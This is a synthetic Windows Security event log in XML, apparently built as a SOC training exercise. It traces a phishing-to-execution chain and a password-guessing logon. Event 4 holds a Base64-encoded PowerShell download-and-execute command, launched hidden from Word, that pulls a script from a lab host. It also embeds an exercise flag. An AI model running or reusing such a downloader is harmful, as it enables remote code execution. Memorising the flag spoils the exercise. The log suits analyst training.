@@ -1,0 +1,249 @@
+<?xml version="1.0" encoding="utf-8"?>
+<!--
+  SYNTHETIC SAMPLE  -  SOC-200 Module 02  -  Security channel
+  Shape matches `Get-WinEvent ... | % { $_.ToXml() }` wrapped in a single <Events> root.
+  Host WS01 (domain CORP). Scenario date 2026-12-15. Everything here is fake lab data;
+  IPs are RFC1918 and names are invented. Read it, don't run it.
+
+  Accounts:  CORP\jsmith  = S-1-5-21-1532298917-3312911208-2234762894-1114
+             CORP\Administrator = ...-500      SYSTEM = S-1-5-18
+  Hex PID crib: 0x1018 = 4120 (winword), 0x1a2c = 6700 (powershell)
+-->
+<Events>
+
+  <!-- [1] 08:58:07  BENIGN morning interactive logon (type 2) -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing" Guid="{54849625-5478-4994-a5ba-3e3b0328c30d}"/>
+      <EventID>4624</EventID><Version>2</Version><Level>0</Level><Task>12544</Task>
+      <Channel>Security</Channel><Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T08:58:07.114220100Z"/>
+      <EventRecordID>88201</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserSid">S-1-5-18</Data>
+      <Data Name="SubjectUserName">WS01$</Data>
+      <Data Name="SubjectDomainName">CORP</Data>
+      <Data Name="TargetUserSid">S-1-5-21-1532298917-3312911208-2234762894-1114</Data>
+      <Data Name="TargetUserName">jsmith</Data>
+      <Data Name="TargetDomainName">CORP</Data>
+      <Data Name="TargetLogonId">0x3b4f12</Data>
+      <Data Name="LogonType">2</Data>
+      <Data Name="LogonProcessName">User32</Data>
+      <Data Name="AuthenticationPackageName">Negotiate</Data>
+      <Data Name="WorkstationName">WS01</Data>
+      <Data Name="IpAddress">127.0.0.1</Data>
+      <Data Name="IpPort">0</Data>
+      <Data Name="ProcessName">C:\Windows\System32\winlogon.exe</Data>
+    </EventData>
+  </Event>
+
+  <!-- [2] 09:01:33  BENIGN  explorer.exe -> OUTLOOK.EXE -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing" Guid="{54849625-5478-4994-a5ba-3e3b0328c30d}"/>
+      <EventID>4688</EventID><Version>2</Version><Level>0</Level><Channel>Security</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T09:01:33.552010000Z"/>
+      <EventRecordID>88240</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserSid">S-1-5-21-1532298917-3312911208-2234762894-1114</Data>
+      <Data Name="SubjectUserName">jsmith</Data>
+      <Data Name="SubjectDomainName">CORP</Data>
+      <Data Name="SubjectLogonId">0x3b4f12</Data>
+      <Data Name="NewProcessId">0x15c4</Data>
+      <Data Name="NewProcessName">C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE</Data>
+      <Data Name="TokenElevationType">%%1938</Data>
+      <Data Name="ProcessId">0x0f90</Data>
+      <Data Name="ParentProcessName">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">"C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE"</Data>
+    </EventData>
+  </Event>
+
+  <!-- [3] 09:02:10  BENIGN  explorer.exe -> chrome.exe -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing" Guid="{54849625-5478-4994-a5ba-3e3b0328c30d}"/>
+      <EventID>4688</EventID><Version>2</Version><Level>0</Level><Channel>Security</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T09:02:10.880034000Z"/>
+      <EventRecordID>88255</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserSid">S-1-5-21-1532298917-3312911208-2234762894-1114</Data>
+      <Data Name="SubjectUserName">jsmith</Data>
+      <Data Name="SubjectDomainName">CORP</Data>
+      <Data Name="SubjectLogonId">0x3b4f12</Data>
+      <Data Name="NewProcessId">0x1d88</Data>
+      <Data Name="NewProcessName">C:\Program Files\Google\Chrome\Application\chrome.exe</Data>
+      <Data Name="TokenElevationType">%%1938</Data>
+      <Data Name="ProcessId">0x0f90</Data>
+      <Data Name="ParentProcessName">C:\Windows\explorer.exe</Data>
+      <Data Name="CommandLine">"C:\Program Files\Google\Chrome\Application\chrome.exe"</Data>
+    </EventData>
+  </Event>
+
+  <!-- [4] 10:03:42  *** winword.exe -> powershell.exe -enc  (phishing -> execution) *** -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing" Guid="{54849625-5478-4994-a5ba-3e3b0328c30d}"/>
+      <EventID>4688</EventID><Version>2</Version><Level>0</Level><Channel>Security</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:03:42.207755000Z"/>
+      <EventRecordID>88613</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserSid">S-1-5-21-1532298917-3312911208-2234762894-1114</Data>
+      <Data Name="SubjectUserName">jsmith</Data>
+      <Data Name="SubjectDomainName">CORP</Data>
+      <Data Name="SubjectLogonId">0x3b4f12</Data>
+      <Data Name="NewProcessId">0x1a2c</Data>
+      <Data Name="NewProcessName">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="TokenElevationType">%%1938</Data>
+      <Data Name="ProcessId">0x1018</Data>
+      <Data Name="ParentProcessName">C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</Data>
+      <Data Name="CommandLine">powershell.exe -nop -w hidden -enc JAB3ACAAPQAgAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAgACQAdwAuAEQAbwB3AG4AbABvAGEAZABGAGkAbABlACgAJwBoAHQAdABwADoALwAvAHUAcABkAGEAdABlAHMALgBsAGEAYgAuAGwAbwBjAGEAbAA6ADgAMAA4ADAALwB1AC4AcABzADEAJwAsACAAIgAkAGUAbgB2ADoAQQBQAFAARABBAFQAQQBcAHUAcABkAGEAdABlAC4AcABzADEAIgApADsAIABJAEUAWAAgACgARwBlAHQALQBDAG8AbgB0AGUAbgB0ACAAIgAkAGUAbgB2ADoAQQBQAFAARABBAFQAQQBcAHUAcABkAGEAdABlAC4AcABzADEAIgAgAC0AUgBhAHcAKQAgACMAIABmAGwAYQBnACAAUwBPAEMAMgAwADAAewBzAGIAXwBsADAAZwBfAHIAZQB2AGUAYQBsAHMAXwB0AGgAZQBfAGQAbwB3AG4AbABvAGEAZABlAHIAfQA=</Data>
+    </EventData>
+  </Event>
+
+  <!-- [5-8] 10:05:12..18  4625 failed logons, Administrator, type 3, from 10.10.10.50 (bad password) -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing" Guid="{54849625-5478-4994-a5ba-3e3b0328c30d}"/>
+      <EventID>4625</EventID><Version>0</Version><Level>0</Level><Channel>Security</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:05:12.001000000Z"/>
+      <EventRecordID>88790</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserSid">S-1-0-0</Data>
+      <Data Name="TargetUserName">Administrator</Data>
+      <Data Name="TargetDomainName">WS01</Data>
+      <Data Name="Status">0xc000006d</Data>
+      <Data Name="SubStatus">0xc000006a</Data>
+      <Data Name="LogonType">3</Data>
+      <Data Name="LogonProcessName">NtLmSsp</Data>
+      <Data Name="AuthenticationPackageName">NTLM</Data>
+      <Data Name="WorkstationName">KALI</Data>
+      <Data Name="IpAddress">10.10.10.50</Data>
+      <Data Name="IpPort">51344</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing" Guid="{54849625-5478-4994-a5ba-3e3b0328c30d}"/>
+      <EventID>4625</EventID><Version>0</Version><Level>0</Level><Channel>Security</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:05:14.310000000Z"/>
+      <EventRecordID>88792</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserSid">S-1-0-0</Data>
+      <Data Name="TargetUserName">Administrator</Data>
+      <Data Name="TargetDomainName">WS01</Data>
+      <Data Name="Status">0xc000006d</Data>
+      <Data Name="SubStatus">0xc000006a</Data>
+      <Data Name="LogonType">3</Data>
+      <Data Name="LogonProcessName">NtLmSsp</Data>
+      <Data Name="AuthenticationPackageName">NTLM</Data>
+      <Data Name="WorkstationName">KALI</Data>
+      <Data Name="IpAddress">10.10.10.50</Data>
+      <Data Name="IpPort">51361</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing" Guid="{54849625-5478-4994-a5ba-3e3b0328c30d}"/>
+      <EventID>4625</EventID><Version>0</Version><Level>0</Level><Channel>Security</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:05:16.620000000Z"/>
+      <EventRecordID>88795</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserSid">S-1-0-0</Data>
+      <Data Name="TargetUserName">Administrator</Data>
+      <Data Name="TargetDomainName">WS01</Data>
+      <Data Name="Status">0xc000006d</Data>
+      <Data Name="SubStatus">0xc000006a</Data>
+      <Data Name="LogonType">3</Data>
+      <Data Name="LogonProcessName">NtLmSsp</Data>
+      <Data Name="AuthenticationPackageName">NTLM</Data>
+      <Data Name="WorkstationName">KALI</Data>
+      <Data Name="IpAddress">10.10.10.50</Data>
+      <Data Name="IpPort">51379</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing" Guid="{54849625-5478-4994-a5ba-3e3b0328c30d}"/>
+      <EventID>4625</EventID><Version>0</Version><Level>0</Level><Channel>Security</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:05:18.930000000Z"/>
+      <EventRecordID>88798</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserSid">S-1-0-0</Data>
+      <Data Name="TargetUserName">Administrator</Data>
+      <Data Name="TargetDomainName">WS01</Data>
+      <Data Name="Status">0xc000006d</Data>
+      <Data Name="SubStatus">0xc000006a</Data>
+      <Data Name="LogonType">3</Data>
+      <Data Name="LogonProcessName">NtLmSsp</Data>
+      <Data Name="AuthenticationPackageName">NTLM</Data>
+      <Data Name="WorkstationName">KALI</Data>
+      <Data Name="IpAddress">10.10.10.50</Data>
+      <Data Name="IpPort">51402</Data>
+    </EventData>
+  </Event>
+
+  <!-- [9] 10:05:22  4624 SUCCESS Administrator, type 3, from 10.10.10.50 (guess landed) -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing" Guid="{54849625-5478-4994-a5ba-3e3b0328c30d}"/>
+      <EventID>4624</EventID><Version>2</Version><Level>0</Level><Channel>Security</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:05:22.447000000Z"/>
+      <EventRecordID>88803</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserSid">S-1-0-0</Data>
+      <Data Name="SubjectUserName">-</Data>
+      <Data Name="TargetUserSid">S-1-5-21-1532298917-3312911208-2234762894-500</Data>
+      <Data Name="TargetUserName">Administrator</Data>
+      <Data Name="TargetDomainName">WS01</Data>
+      <Data Name="TargetLogonId">0x9f22ab</Data>
+      <Data Name="LogonType">3</Data>
+      <Data Name="LogonProcessName">NtLmSsp</Data>
+      <Data Name="AuthenticationPackageName">NTLM</Data>
+      <Data Name="WorkstationName">KALI</Data>
+      <Data Name="IpAddress">10.10.10.50</Data>
+      <Data Name="IpPort">51440</Data>
+      <Data Name="ProcessName">-</Data>
+    </EventData>
+  </Event>
+
+  <!-- [10] 10:05:22  4672 Special privileges assigned to the Administrator logon above -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing" Guid="{54849625-5478-4994-a5ba-3e3b0328c30d}"/>
+      <EventID>4672</EventID><Version>0</Version><Level>0</Level><Channel>Security</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:05:22.448000000Z"/>
+      <EventRecordID>88804</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserSid">S-1-5-21-1532298917-3312911208-2234762894-500</Data>
+      <Data Name="SubjectUserName">Administrator</Data>
+      <Data Name="SubjectDomainName">WS01</Data>
+      <Data Name="SubjectLogonId">0x9f22ab</Data>
+      <Data Name="PrivilegeList">SeSecurityPrivilege
+			SeBackupPrivilege
+			SeRestorePrivilege
+			SeTakeOwnershipPrivilege
+			SeDebugPrivilege
+			SeImpersonatePrivilege</Data>
+    </EventData>
+  </Event>
+
+</Events>
